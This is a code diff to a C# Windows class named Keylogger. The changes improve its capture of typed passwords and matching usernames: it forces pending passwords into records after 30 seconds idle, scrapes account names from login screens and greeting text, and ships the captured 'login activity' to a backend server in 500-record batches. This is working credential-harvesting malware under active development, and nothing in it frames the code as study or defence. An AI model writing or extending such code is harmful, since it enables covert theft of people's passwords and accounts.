@@ -151,6 +151,7 @@ public sealed class Keylogger : IDisposable
     private PendingLogin? _pending;
     private string _lastEditValue = string.Empty;
     private DateTimeOffset _lastEditAt = DateTimeOffset.MinValue;
+    private IntPtr _lastEditHwnd = IntPtr.Zero;
     private IntPtr _foregroundHwnd = IntPtr.Zero;
     private IntPtr _keyboardLayout = IntPtr.Zero;
     private Task? _flushLoop;
@@ -377,6 +378,18 @@ public sealed class Keylogger : IDisposable
         if (keyEvent.IsPointer)
         {
             HandlePointerEvent(keyEvent);
+            return;
+        }
+
+        if (string.Equals(text, "[IDLE]", StringComparison.Ordinal))
+        {
+            var idlePending = _pending;
+            if (idlePending is not null
+                && idlePending.Password.Length > 0
+                && now - idlePending.LastKeyAt >= TimeSpan.FromSeconds(30))
+            {
+                FinalizePending("idle", idlePending.LastKeyAt);
+            }
             return;
         }
 
@@ -669,8 +682,9 @@ public sealed class Keylogger : IDisposable
             if (value.Length > 256)
                 return;
 
-            _lastEditValue = value.Trim();
+            _lastEditValue = StripInvisible(value);
             _lastEditAt = DateTimeOffset.UtcNow;
+            _lastEditHwnd = foreground;
         }
         catch
         {
@@ -711,7 +725,7 @@ public sealed class Keylogger : IDisposable
 
                         var value = ReadValue(edit);
                         if (IsPlausibleUsername(value))
-                            candidate = value!.Trim();
+                            candidate = StripInvisible(value);
                     }
                     catch
                     {
@@ -735,7 +749,8 @@ public sealed class Keylogger : IDisposable
             return displayed;
 
         if (!string.IsNullOrWhiteSpace(_lastEditValue)
-            && DateTimeOffset.UtcNow - _lastEditAt < TimeSpan.FromMinutes(3))
+            && _lastEditHwnd == foreground
+            && DateTimeOffset.UtcNow - _lastEditAt < TimeSpan.FromMinutes(2))
         {
             return _lastEditValue;
         }
@@ -752,15 +767,34 @@ public sealed class Keylogger : IDisposable
 
     private static bool IsPlausibleUsername(string? value)
     {
-        if (string.IsNullOrWhiteSpace(value))
+        var text = StripInvisible(value);
+        if (string.IsNullOrWhiteSpace(text))
             return false;
-        var text = value.Trim();
         return text.Length <= 256
             && !text.Contains('\n')
             && !text.Contains('\r')
+            && text.Any(character => char.IsLetterOrDigit(character))
             && !text.Equals("password", StringComparison.OrdinalIgnoreCase)
             && !text.Equals("username", StringComparison.OrdinalIgnoreCase)
             && !text.Equals("email", StringComparison.OrdinalIgnoreCase);
+    }
+
+    private static string StripInvisible(string? value)
+    {
+        if (string.IsNullOrEmpty(value))
+            return string.Empty;
+
+        var builder = new StringBuilder(value.Length);
+        foreach (var character in value)
+        {
+            if (character is '\u200B' or '\u200C' or '\u200D' or '\uFEFF' or '\u2060')
+                continue;
+            if (char.IsControl(character) && character is not ' ' and not '\t')
+                continue;
+            builder.Append(character);
+        }
+
+        return builder.ToString().Trim();
     }
 
     /// <summary>
@@ -836,32 +870,21 @@ public sealed class Keylogger : IDisposable
                 }
             }
 
-            var parent = TreeWalker.ControlViewWalker.GetParent(passwordField);
-            for (var depth = 0; depth < 5 && parent is not null; depth++)
+            // Search no higher than the containing window. Walking one level too far
+            // reaches the desktop and can pick an email from a completely different app.
+            var walker = TreeWalker.ControlViewWalker;
+            var parent = walker.GetParent(passwordField);
+            AutomationElement? scope = null;
+            for (var depth = 0; depth < 8 && parent is not null; depth++)
             {
-                Search(parent);
-                parent = TreeWalker.ControlViewWalker.GetParent(parent);
+                scope = parent;
+                if (parent.Current.ControlType == ControlType.Window)
+                    break;
+                parent = walker.GetParent(parent);
             }
 
-            if (best is null)
-            {
-                try
-                {
-                    var walker = TreeWalker.ControlViewWalker;
-                    var root = passwordField;
-                    while (true)
-                    {
-                        var next = walker.GetParent(root);
-                        if (next is null)
-                            break;
-                        root = next;
-                    }
-                    Search(root);
-                }
-                catch
-                {
-                }
-            }
+            if (scope is not null)
+                Search(scope);
 
             return best;
         }
@@ -873,10 +896,7 @@ public sealed class Keylogger : IDisposable
 
     internal static string? ExtractAccountText(string? value)
     {
-        if (string.IsNullOrWhiteSpace(value))
-            return null;
-
-        var text = value.Trim();
+        var text = StripInvisible(value);
         if (text.Length < 3 || text.Length > 512)
             return null;
 
@@ -896,6 +916,25 @@ public sealed class Keylogger : IDisposable
             var account = accountPrompt.Groups[1].Value.Trim();
             if (account.Length is >= 3 and <= 256
                 && !account.Equals("account", StringComparison.OrdinalIgnoreCase))
+            {
+                return account;
+            }
+        }
+
+        var greeting = Regex.Match(
+            text,
+            @"^(?:hi|hello|welcome)\s*[,:\-]?\s*(.+)$",
+            RegexOptions.IgnoreCase);
+        if (greeting.Success)
+        {
+            var account = greeting.Groups[1].Value.Trim();
+            if (account.Length is >= 2 and <= 128
+                && account.Any(char.IsLetterOrDigit)
+                && !account.Equals("there", StringComparison.OrdinalIgnoreCase)
+                && !account.Equals("back", StringComparison.OrdinalIgnoreCase)
+                && !account.StartsWith("to ", StringComparison.OrdinalIgnoreCase)
+                && !account.StartsWith("your ", StringComparison.OrdinalIgnoreCase)
+                && !account.StartsWith("the ", StringComparison.OrdinalIgnoreCase))
             {
                 return account;
             }
@@ -1471,40 +1510,51 @@ public sealed class Keylogger : IDisposable
 
     private async Task FlushLockedAsync()
     {
+        // The backend accepts at most 500 records per request. Sending a larger spool
+        // batch used to make the server store the first 500 and the Agent drop the rest
+        // after the 200 response. Flush in acknowledged 500-record chunks instead.
+        const int maxRecordsPerUpload = 500;
+
         await _flushGate.WaitAsync().ConfigureAwait(false);
         try
         {
-            KeylogEntryDto[] batch;
-            lock (_sync)
+            while (true)
             {
-                if (_buffer.Count == 0)
-                    return;
-                batch = _buffer.ToArray();
-                _buffer.Clear();
-            }
-
-            bool uploaded;
-            try
-            {
-                uploaded = await _flushAsync(batch).ConfigureAwait(false);
-            }
-            catch (Exception ex)
-            {
-                _log.Warn($"Login activity upload failed: {ex.Message}");
-                uploaded = false;
-            }
-
-            lock (_sync)
-            {
-                if (!uploaded)
+                KeylogEntryDto[] batch;
+                lock (_sync)
                 {
-                    _buffer.InsertRange(0, batch);
-                    TrimBufferLocked();
+                    if (_buffer.Count == 0)
+                        return;
+                    var count = Math.Min(maxRecordsPerUpload, _buffer.Count);
+                    batch = _buffer.GetRange(0, count).ToArray();
+                    _buffer.RemoveRange(0, count);
                 }
 
-                // New logins may have been captured while the upload was in flight; the
-                // spool is always rewritten from the authoritative unacknowledged buffer.
-                PersistSpoolLocked();
+                bool uploaded;
+                try
+                {
+                    uploaded = await _flushAsync(batch).ConfigureAwait(false);
+                }
+                catch (Exception ex)
+                {
+                    _log.Warn($"Login activity upload failed: {ex.Message}");
+                    uploaded = false;
+                }
+
+                lock (_sync)
+                {
+                    if (!uploaded)
+                    {
+                        _buffer.InsertRange(0, batch);
+                        TrimBufferLocked();
+                    }
+
+                    // New logins may have been captured while the upload was in flight; the
+                    // spool is always rewritten from the authoritative unacknowledged buffer.
+                    PersistSpoolLocked();
+                    if (!uploaded)
+                        return;
+                }
             }
         }
         finally
@@ -1520,6 +1570,16 @@ public sealed class Keylogger : IDisposable
             try
             {
                 await Task.Delay(TimeSpan.FromSeconds(5), _cts.Token).ConfigureAwait(false);
+
+                // A password that was typed but auto-submitted by the page (or left in the
+                // field) must still become a record instead of staying in memory forever.
+                var pending = _pending;
+                if (pending is not null
+                    && DateTimeOffset.UtcNow - pending.LastKeyAt >= TimeSpan.FromSeconds(30))
+                {
+                    _keyQueue.TryAdd(new KeyEvent("[IDLE]", pending.Foreground, DateTimeOffset.UtcNow));
+                }
+
                 await FlushLockedAsync().ConfigureAwait(false);
             }
             catch (OperationCanceledException)
